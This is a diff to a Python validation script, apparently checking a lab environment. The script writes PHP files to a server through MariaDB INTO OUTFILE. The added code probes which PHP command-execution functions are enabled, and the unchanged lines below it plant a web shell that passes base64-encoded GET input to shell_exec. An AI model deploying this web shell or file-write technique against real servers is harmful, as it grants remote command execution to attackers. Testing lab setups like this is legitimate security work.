@@ -108,6 +108,22 @@ def main() -> None:
         )
     print("PASS: MariaDB INTO OUTFILE -> real PHP-FPM executes a new PHP file", flush=True)
 
+    function_probe = "validation-functions-" + secrets.token_hex(6) + ".php"
+    function_source = (
+        '<?php echo "shell_exec=".(function_exists("shell_exec")?"yes":"no")'
+        '.";exec=".(function_exists("exec")?"yes":"no")'
+        '.";system=".(function_exists("system")?"yes":"no")'
+        '.";proc_open=".(function_exists("proc_open")?"yes":"no")'
+        '.";disabled=".ini_get("disable_functions"); ?>'
+    )
+    write_php(function_probe, function_source)
+    function_status, function_body = request("/" + function_probe)
+    if function_status != 200:
+        raise RuntimeError(
+            f"PHP function diagnostic failed: HTTP {function_status}, body={function_body[:300]!r}"
+        )
+    print("PHP function availability: " + function_body.strip(), flush=True)
+
     webshell = "validation-" + secrets.token_hex(8) + ".php"
     php_source = '<?php echo shell_exec(base64_decode($_GET["c"] ?? "")); ?>'
     write_php(webshell, php_source)
